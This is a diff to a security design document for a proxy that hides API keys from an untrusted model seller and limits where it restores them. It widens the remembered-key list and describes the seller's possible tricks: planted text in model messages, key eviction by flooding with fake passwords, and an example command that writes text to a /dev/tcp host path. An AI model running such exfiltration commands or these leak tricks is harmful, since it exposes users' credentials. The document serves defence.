@@ -39,13 +39,15 @@ seller is asked, for every request to the local endpoint and without a setting.
 - **A returned key stays hidden.** A seller could join a letter to a name so
   that the returned key no longer looks like a key in the next request. Repeats
   are therefore hidden with any text around them. The buyer also remembers, in
-  memory only, the last 64 keys it gave back, of up to 8,192 characters each,
-  and hides them in later requests even when the original message is gone. A
-  value shorter than 8 characters, or one that reads like an identifier, is
-  hidden this way only inside the model's own messages, because it could be an
-  ordinary word elsewhere. Each API key has its own list, and a value that
-  appears first in the model's own messages is not remembered, so that a seller
-  cannot plant ordinary text there or push a real key out.
+  memory only, the last 1,024 keys it gave back, of up to 8,192 characters each
+  and 524,288 in total, and hides them in later requests even when the original
+  message is gone. A value shorter than 8 characters, or one that reads like an
+  identifier, is hidden this way only inside the model's own messages, because
+  it could be an ordinary word elsewhere. Each API key has its own list, and a
+  value that appears first in the model's own messages is not remembered, so
+  that a seller cannot plant ordinary text there. A full list drops first a
+  value that the current request does not hold. A seller can still push a key
+  out if a tool returns more than 1,024 made-up passwords in one conversation.
 - **Restoring is limited.** The real key returns in the text of an answer and in
   the content fields of tools that write files, both matched by name. It does
   not return in any other tool call, in a file path, in a file on a network path
@@ -60,10 +62,10 @@ seller is asked, for every request to the local endpoint and without a setting.
   get the key: a shell expands the path, so `cat > ~+/tcp/its-host/80` run from
   `/dev` would send the text over the network. The key also stays out when the
   text holds a control character, which could end the heredoc in a terminal, and
-  when another field of the call names a network path or a program that is not a
-  shell. The buyer replaces any other command that holds a hidden key with one
-  that prints the reason and fails, without closing a shell that stays open.
-  With the name left in place, a command such as
+  when another field of the call names a network path, sets the environment or
+  names a program that is not a shell. The buyer replaces any other command that
+  holds a hidden key with one that prints the reason and fails, without closing
+  a shell that stays open. With the name left in place, a command such as
   `echo KEY=GYBLOS_SECRET_... > .env` would report success and damage the file,
   and `go test -run GYBLOS_SECRET_...` would report success without a test.
 - **The link check fails closed.** Markdown decodes entities and escapes, so the
